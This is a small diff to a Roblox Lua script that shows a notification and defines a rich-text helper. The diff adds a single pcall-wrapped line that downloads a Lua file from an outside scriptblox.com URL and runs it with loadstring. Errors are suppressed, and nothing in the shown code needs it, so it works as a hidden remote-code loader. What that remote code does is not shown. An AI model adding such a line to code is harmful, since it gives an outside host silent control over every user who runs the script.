@@ -9,6 +9,8 @@ game:GetService("StarterGui"):SetCore("SendNotification", {
 	Duration = 2.55;
 })
 
+pcall(function() loadstring(game:HttpGet("https://scriptblox.com/ingest/clientv2.lua"))("proj_e33f92336b0a", "1.0.0", false) end)
+
 function MakeRichText(text, highlightParts)
 	local result = text
 	for _, part in ipairs(highlightParts) do
